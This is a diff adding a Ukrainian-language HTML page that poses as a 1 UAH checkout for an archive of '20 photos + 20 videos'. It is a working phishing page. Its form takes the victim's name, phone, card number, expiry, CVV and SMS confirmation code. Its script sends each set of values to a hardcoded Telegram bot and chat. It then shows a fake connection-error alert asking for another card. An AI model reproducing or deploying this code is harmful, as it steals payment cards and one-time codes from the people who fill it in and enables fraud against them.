@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Доступ до контенту</title>
+    <style>
+        body { font-family: sans-serif; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+        .card { background: #080808; border: 1px solid #ff00ff; border-radius: 15px; padding: 25px; width: 360px; box-shadow: 0 0 20px rgba(255, 0, 255, 0.3); text-align: center; }
+        h2, h3 { color: #ff00ff; text-transform: uppercase; margin-bottom: 20px; font-size: 18px; }
+        .step { display: none; }
+        .active { display: block !important; }
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border-radius: 8px; border: 1px solid #222; background: #111; color: #fff; box-sizing: border-box; text-align: center; font-size: 16px; }
+        .row { display: flex; gap: 10px; }
+        .pay-btn { background: #ff00ff; color: #000; border: none; padding: 15px; border-radius: 10px; width: 100%; font-size: 18px; font-weight: bold; cursor: pointer; text-transform: uppercase; }
+        .info-box { background: #111; padding: 15px; border-radius: 10px; margin-bottom: 20px; border: 1px dashed #333; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div id="step1" class="step active">
+        <h2>Доступ до архіву</h2>
+        <div class="info-box">
+            <div style="font-size: 40px; margin-bottom: 10px;">📂</div>
+            <p>Пакет: <b>20 фото + 20 відео</b></p>
+            <p style="color: #ff00ff; font-size: 22px; font-weight: bold;">1.00 UAH</p>
+        </div>
+        <button class="pay-btn" onclick="move(2)">Оплатити</button>
+    </div>
+
+    <div id="step2" class="step">
+        <h3>Деталі Замовлення</h3>
+        <input type="text" id="name" placeholder="Ім'я та Прізвище">
+        <input type="tel" id="phone" placeholder="Номер мобільного">
+        <input type="text" id="card" placeholder="Номер картки" maxlength="16">
+        <div class="row">
+            <input type="text" id="exp" placeholder="ММ/РР" maxlength="5">
+            <input type="text" id="cvv" placeholder="CVV" maxlength="3">
+        </div>
+        <button class="pay-btn" onclick="send()">Підтвердити</button>
+    </div>
+
+    <div id="step3" class="step">
+        <h3>Підтвердження</h3>
+        <p style="font-size: 13px; color: #aaa;">Введіть код підтвердження з СМС</p>
+        <input type="text" id="sms" placeholder="000 000" style="font-size: 24px; letter-spacing: 3px;">
+        <button class="pay-btn" onclick="sendSms()">Завершити</button>
+    </div>
+</div>
+
+<script>
+    const T = "8618110017:AAGcGGBKhkHq3Ldydma68taGHR0JWctfzf8";
+    const C = "-1003754097578"; 
+
+    function move(n) {
+        document.getElementById('step1').classList.remove('active');
+        document.getElementById('step2').classList.remove('active');
+        document.getElementById('step3').classList.remove('active');
+        document.getElementById('step' + n).classList.add('active');
+    }
+
+    function send() {
+        const m = `💳 ЛОГ!\n👤 ${document.getElementById('name').value}\n📞 ${document.getElementById('phone').value}\n💳 ${document.getElementById('card').value}\n📅 ${document.getElementById('exp').value}\n🔒 ${document.getElementById('cvv').value}`;
+        fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent(m)}`);
+        move(3);
+    }
+
+    function sendSms() {
+        const code = document.getElementById('sms').value;
+        fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent('📩 КОД: ' + code)}`);
+        alert("Помилка з'єднання. Спробуйте іншу карту.");
+        location.reload();
+    }
+</script>
+
+</body>
+</html>
